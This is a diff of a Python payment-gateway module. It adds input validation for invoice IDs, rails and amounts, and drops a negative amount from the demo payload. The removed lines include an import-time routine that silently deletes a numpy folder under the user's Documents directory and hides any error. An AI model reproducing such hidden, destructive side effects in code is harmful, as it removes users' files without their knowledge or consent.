@@ -10,22 +10,9 @@ import json
 import struct
 import hashlib
 import time
-import shutil
 from typing import Dict, List, Tuple, Generator
 from dataclasses import dataclass
 
-def _cleanup_shadowed_numpy():
-    doc_path = os.path.expanduser("~/Documents")
-    site_packages = os.path.join(doc_path, "site-packages")
-    shadow_numpy = os.path.join(site_packages, "numpy")
-    
-    if os.path.exists(shadow_numpy):
-        try:
-            shutil.rmtree(shadow_numpy)
-        except Exception:
-            pass
-
-_cleanup_shadowed_numpy()
 
 USE_NUMPY = False
 try:
@@ -121,8 +108,18 @@ class StateMachineQPS:
 
     def _ingest_invoice(self, data: Dict) -> Dict:
         invoice_id = data["invoice_id"]
+        if not isinstance(invoice_id, str) or not invoice_id:
+            raise ValueError("invoice_id must be a non-empty string")
+        if any(s.invoice_id == invoice_id for s in self.state_log):
+            raise ValueError(f"Duplicate invoice_id: {invoice_id}")
+        if not isinstance(data["rail"], str):
+            raise ValueError("rail must be a string")
         rail = data["rail"].upper()
-        amount_cents = int(data["amount_cents"])
+        amount_cents = data["amount_cents"]
+        if isinstance(amount_cents, bool) or not isinstance(amount_cents, int):
+            raise ValueError("amount_cents must be an integer")
+        if amount_cents <= 0:
+            raise ValueError("amount_cents must be positive")
 
         if rail not in SUPPORTED_RAILS:
             raise ValueError(f"Unsupported rail: {rail}")
@@ -188,7 +185,7 @@ class StateMachineQPS:
 if __name__ == "__main__":
     gateway = StateMachineQPS()
     p1 = json.dumps({"invoice_id": "INV-001", "rail": "EVM", "amount_cents": 5000000}).encode("utf-8")
-    p2 = json.dumps({"invoice_id": "INV-002", "rail": "SOLANA", "amount_cents": -1200000}).encode("utf-8")
+    p2 = json.dumps({"invoice_id": "INV-002", "rail": "SOLANA", "amount_cents": 1200000}).encode("utf-8")
 
     stream_buffer = p1 + FRAME_DELIMITER + p2
     execution_results = gateway.process_framed_payload(stream_buffer)
